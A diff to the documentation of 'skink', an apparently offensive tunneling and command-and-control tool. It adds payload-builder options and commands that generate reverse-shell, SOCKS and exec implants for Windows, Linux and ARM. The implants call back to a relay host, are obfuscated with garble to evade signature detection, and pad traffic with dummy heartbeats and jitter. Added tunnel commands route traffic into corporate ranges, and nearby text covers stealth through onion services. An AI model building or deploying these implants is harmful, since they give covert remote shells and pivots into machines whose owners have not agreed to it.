@@ -162,13 +162,34 @@ skink payload shell --relay relay.example.com:9090 --pass SECRET \
 nc relay.example.com <PORT>
 ```
 
-For cross-platform delivery:
+Full set of payload options:
+```bash
+--relay value              tunnel relay server (default: "127.0.0.1:9090")
+--pass value               relay password (default: "pass123")
+--subdomain value          requested subdomain (random if empty)
+--password value           Basic Auth password for HTTP tunnel
+--transport value          tcp, wss, quic (default: "tcp")
+--heartbeat value          heartbeat interval (default: 30)
+--jitter value             heartbeat jitter 0.0-1.0 (default: 0.4)
+--dummy-traffic value      dummy heartbeat interval, e.g. 30s
+--outfile value, -o value  output path (default: auto-named)
+--os value                 linux, windows, darwin (default: "linux")
+--arch value               amd64, arm64, 386, arm (default: "amd64")
+--garble                   obfuscate with garble
+--socks5-port PORT         local SOCKS5 port (socks only, default: 1080)
+```
+
+For cross-platform delivery with traffic obfuscation:
 ```bash
 skink payload shell --relay relay.example.com:9090 --pass SECRET \
-  --os windows --arch amd64 --outfile payload.exe --garble
+  --os windows --arch amd64 --outfile payload.exe --garble \
+  --dummy-traffic 30s --jitter 0.5
 
 skink payload socks --relay relay.example.com:9090 --pass SECRET \
-  --os linux --arch arm64 --outfile payload.elf
+  --os linux --arch arm64 --outfile payload.elf --subdomain mypivot
+
+skink payload exec --relay relay.example.com:9090 --pass SECRET \
+  --transport wss --outfile agent.elf
 ```
 
 The binary is statically linked (CGO_ENABLED=0 for shell/exec/socks; DLL requires CGO). Garble obfuscates with `-literals -tiny -seed=random` for reduced signature matching.
@@ -207,6 +228,8 @@ The operator connects to the port allocated on `relay1`; traffic is spliced thro
 - [ ] Restrict `9092` (metrics) to a monitoring IP; never expose publicly.
 - [ ] Consider a Noise static keypair (`skink noise-keygen`) for tunnel registration so unknown clients cannot register even with the passphrase. Note: Noise key CLI consumption is not yet wired — only key generation exists.
 - [ ] Use `--private` tunnels for sensitive services (token-only access, no public port allocated).
+- [ ] Restrict proxy access with `--tunnel-allowlist` (comma-separated CIDR/IP allowlist).
+- [ ] Only enable `--allow-exec` on the relay if `skink exec` is explicitly needed (it allows remote command execution).
 - [ ] Put the relay behind fail2ban on `9090` if you see registration spam.
 - [ ] For maximum stealth, run the relay as a `.onion` hidden service (section 3) — no public TCP port at all.
 - [ ] Rotate `SKINK_PASS` periodically; it is the single shared credential for file transfer.
@@ -240,6 +263,23 @@ skink tunnel --server relay:9090 --pass YOUR_PASSWORD --type tcp --local :22 --a
 # SOCKS5 DNS modes
 skink tunnel --server relay:9090 --pass YOUR_PASSWORD --type socks5 --dns remote   # default
 skink tunnel --server relay:9090 --pass YOUR_PASSWORD --type socks5 --dns local    # client resolves
+skink tunnel --server relay:9090 --pass YOUR_PASSWORD --type socks5 --dns both     # try local, fallback remote
+
+# Dummy traffic padding (breaks silence patterns)
+skink tunnel --server relay:9090 --pass YOUR_PASSWORD --type tcp --local :22 --dummy-traffic 30s
+
+# Built-in compression
+skink tunnel --server relay:9090 --pass YOUR_PASSWORD --type http --local :3000 --compress gzip
+
+# Split tunneling (route/bypass by CIDR or domain)
+skink tunnel --server relay:9090 --pass YOUR_PASSWORD --type socks5 \
+  --route 10.0.0.0/8,*.corp.internal --bypass 0.0.0.0/0
+
+# STUN for UDP NAT traversal
+skink tunnel --server relay:9090 --pass YOUR_PASSWORD --stun-server stun.l.google.com:19302
+
+# Embedded lite relay for P2P fallback
+skink tunnel --server relay:9090 --pass YOUR_PASSWORD --embedded-relay 9999
 ```
 
 ## 8. Opsec notes
